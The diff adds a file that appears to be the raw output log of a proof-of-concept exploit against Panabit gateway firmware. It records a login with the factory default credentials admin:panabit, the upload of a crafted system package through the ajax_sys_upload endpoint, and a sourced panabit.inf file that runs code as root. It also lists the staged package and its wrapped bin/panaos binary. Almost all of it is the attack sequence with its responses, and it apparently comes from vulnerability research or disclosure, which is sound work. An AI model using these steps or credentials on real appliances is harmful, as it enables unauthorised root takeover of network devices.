@@ -1,0 +1,33 @@
+[web server]
+tcp6       0      0 :::443                  :::*                    LISTEN     
+[factory default credential file /usr/ramdisk/admin/.htpasswd]
+admin:panabit
+[package]
+-rw-r--r-- 1 root root 5752275 Dec 29 08:04 /tmp/poc_syspkt.tgz
+bd1cf1fed827e22592ca01f12ea3bd3d  /tmp/poc_syspkt.tgz
+PanabitFREE_TANGr7p5_poc/.htpasswd
+PanabitFREE_TANGr7p5_poc/etc/panabit.inf
+PanabitFREE_TANGr7p5_poc/urlencode
+PanabitFREE_TANGr7p5_poc/bin/panaos
+=== C1 login: POST /login/user.cgi?action=local_login  (admin / panabit, factory default) ===
+{ "code": 0, "msg": "Auth_OK", "pwleft": 0, "token":"5b4a6db1daf254394b189e81ef1ada3f"}
+HTTP/1.0 200 OK
+Set-Cookie: pauser_1798501807=paonline_admin_18050_1798502650_6bb2c1e85a280d85127b8ed65fe8c1e2-443-;Secure=true;Path=/;HTTPOnly
+Set-Cookie: palang=ch;Secure=true;Path=/;
+=== C2 upload: POST /cgi-bin/system/ajax_sys_upload?action=upload_syspkt  (multipart, file=poc_syspkt.tgz) ===
+{ "code": 0, "msg": "OK", "data": {"newdate":"2025-08-27 17:29:31","curjos":"0","newjos":"0","curver":"R8.75[TANG(唐)r7p5]，Build date 2025-08-27 17:29:31","newver":"R8.75[TANG(唐)r7p5]，Build date 2025-08-27 17:29:31"}}
+HTTP/1.0 200 OK
+Content-Type:application/json;charset=gb2312
+[marker written by the sourced etc/panabit.inf (ajax_sys_upload:190)]
+2026-12-29 08:04:11 uploaded-panabit.inf RCE: pid=18058 user=root uid=0 cmdline=/bin/sh ajax_sys_upload 
+uid=0(root) gid=0(root) groups=0(root)
+[staged package /usr/ramdisk/sysupgrade]
+PanabitFREE_TANGr7p5_poc
+-rwxr-xr-x 1 root root     265 Dec 29 07:51 /usr/ramdisk/sysupgrade/PanabitFREE_TANGr7p5_poc/bin/panaos
+-rwxr-xr-x 1 root root 3237072 Aug 27  2025 /usr/ramdisk/sysupgrade/PanabitFREE_TANGr7p5_poc/bin/panaos.real
+-rw-r--r-- 1 root root     457 Dec 29 07:51 /usr/ramdisk/sysupgrade/PanabitFREE_TANGr7p5_poc/etc/panabit.inf
+[bin/panaos on disk before confirm]
+-rwxr-xr-x 1 root root 3237072 Dec 29 07:49 /usr/panabit/bin/panaos
+-rwxr-xr-x 1 root root 3237072 Dec 29 07:50 /usr/ramdisk/bin/panaos
+c43b655e8266bd0ea1b44a79d1fffad0  /usr/panabit/bin/panaos
+exit=0
